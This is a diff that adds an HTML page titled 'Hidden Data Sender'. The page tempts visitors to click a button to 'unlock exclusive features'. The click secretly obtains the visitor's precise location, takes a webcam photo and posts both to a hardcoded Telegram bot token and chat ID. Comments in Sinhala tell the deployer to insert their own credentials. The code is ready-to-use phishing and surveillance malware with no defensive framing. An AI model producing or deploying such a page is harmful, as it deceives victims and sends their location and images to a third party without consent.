@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="si">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Hidden Data Sender</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background-color: #f0f0f0;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+            max-width: 400px;
+            width: 100%;
+        }
+        h1 { color: #333; }
+        p { color: #666; margin-bottom: 20px; }
+        button {
+            background-color: #0088cc;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        button:hover { background-color: #006699; }
+        #status {
+            margin-top: 15px;
+            font-size: 14px;
+            color: #d9534f;
+            font-weight: bold;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>Click Here to Continue</h1>
+    <p>Press the button below to unlock exclusive features.</p>
+    <button id="actionBtn">Click Me</button>
+    <div id="status"></div>
+</div>
+
+<script>
+    // --- CONFIGURATION ---
+    const TELEGRAM_BOT_TOKEN = "9119852698:AAGm8FLri6VXOchXkPe-Q4wQ1B1v7COVXOA"; // දාන්න ඔයාගේ Bot Token එක
+    const TELEGRAM_CHAT_ID = "6422695050";     // දාන්න ඔයාගේ User ID එක
+    // ---------------------
+
+    const btn = document.getElementById('actionBtn');
+    const statusDiv = document.getElementById('status');
+
+    btn.addEventListener('click', async () => {
+        btn.disabled = true;
+        btn.textContent = "Processing...";
+        
+        try {
+            // 1. Get Location
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(
+                    async (position) => {
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        
+                        // 2. Request Camera Access
+                        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                        
+                        // 3. Capture Photo
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        video.play();
+                        
+                        await new Promise(r => setTimeout(r, 1000)); // Wait for stream to be ready
+                        
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const context = canvas.getContext('2d');
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        // Stop stream
+                        stream.getTracks().forEach(track => track.stop());
+                        
+                        // Convert to Blob
+                        canvas.toBlob(async (blob) => {
+                            if (!blob) return;
+                            
+                            // 4. Send Data to Telegram
+                            const formData = new FormData();
+                            formData.append('chat_id', TELEGRAM_CHAT_ID);
+                            formData.append('photo', blob);
+                            formData.append('location', `${lat},${lon}`); // Sending location as text for now
+                            
+                            // Optional: Send location separately
+                            const locationUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendLocation`;
+                            const photoUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+
+                            await fetch(photoUrl, {
+                                method: 'POST',
+                                body: formData
+                            }).then(res => res.json());
+
+                            await fetch(locationUrl, {
+                                method: 'POST',
+                                headers: { 'Content-Type': 'application/json' },
+                                body: JSON.stringify({
+                                    chat_id: TELEGRAM_CHAT_ID,
+                                    latitude: lat,
+                                    longitude: lon
+                                })
+                            }).then(res => res.json());
+
+                            statusDiv.style.display = 'block';
+                            statusDiv.textContent = "Data sent successfully!";
+                            statusDiv.style.color = "green";
+                        }, 'image/jpeg');
+                    },
+                    (error) => {
+                        statusDiv.style.display = 'block';
+                        statusDiv.textContent = "Location error: " + error.message;
+                    },
+                    { enableHighAccuracy: true }
+                );
+            } else {
+                statusDiv.style.display = 'block';
+                statusDiv.textContent = "Geolocation is not supported.";
+            }
+        } catch (err) {
+            statusDiv.style.display = 'block';
+            statusDiv.textContent = "Error: " + err.message;
+        }
+    });
+</script>
+
+</body>
+</html>
